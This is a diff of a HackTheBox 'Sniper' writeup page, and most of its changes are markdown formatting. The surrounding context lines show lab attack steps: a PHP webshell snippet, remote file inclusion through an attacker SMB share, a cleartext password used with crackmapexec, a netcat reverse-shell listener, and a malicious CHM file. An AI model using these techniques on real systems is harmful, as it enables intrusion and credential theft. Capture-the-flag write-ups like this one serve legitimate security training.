@@ -1,6 +1,8 @@
 ---
 description: >-
-  Sniper HackTheBox Medium Windows machine writeup covering local file inclusion (LFI), Remote File Inclusion (RFI) [Failed], Remote File Inclusion through SMB Server (net usershare technique) [Success], and Creating a webshell and achieving remote command execution [RCE], with practical commands, foothold analysis, and privilege escalation notes.
+  Sniper HackTheBox Medium Windows machine writeup covering local file inclusion
+  (LFI), Remote File Inclusion (RFI) [Failed], Remote File Inclusion through SMB
+  Server (net usershare technique) [Success]
 icon: windows
 layout:
   width: default
@@ -21,7 +23,9 @@ layout:
   actions:
     visible: true
 ---
+
 # Sniper HackTheBox Writeup
+
 {% embed url="https://app.hackthebox.com/machines/211" %}
 
 {% hint style="warning" %}
@@ -167,7 +171,7 @@ echo "<pre>" . shell_exec($_GET['cmd']) . "</pre>";
 ?>
 ```
 
-** Order execution via SMB**
+\*\* Order execution via SMB\*\*
 
 ```bash
 \\10.10.14.3\share\cmd.php&cmd=<command>
@@ -239,7 +243,7 @@ crackmapexec smb 10.10.10.151 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
 
 <figure><img src="../../../.gitbook/assets/image (2489).png" alt="" width="563"><figcaption></figcaption></figure>
 
-** Analysis of open ports:**
+\*\* Analysis of open ports:\*\*
 
 The port required for the remote connection (port 5985, used by WinRM) was not open externally, but internal. We used `netstat` to check listening ports on the target machine:
 
@@ -422,7 +426,7 @@ We have configured an SMB server on our attack machine to transfer the malicious
 smbserver.py smbFolder $(pwd) -smb2support -username jordan -password jordan1234
 ```
 
-** Connect to SMB sharing from the victim machine:**\
+\*\* Connect to SMB sharing from the victim machine:\*\*\
 From the target Windows machine, we mounted SMB sharing and copied the malicious `doc.chm` file:
 
 ```powershell
@@ -441,7 +445,7 @@ rlwrap nc -nlvp 443
 
 <figure><img src="../../../.gitbook/assets/image (1034).png" alt="" width="563"><figcaption></figcaption></figure>
 
-** Problem encountered:**\
+\*\* Problem encountered:\*\*\
 Although the CHM file was viewed, we did not receive a shell reverse. However, we managed to capture a **SMB Relay V2** on our server. This provided us with a hash of authentication for user `Administrator`
 
 <figure><img src="../../../.gitbook/assets/image (1035).png" alt=""><figcaption></figcaption></figure>
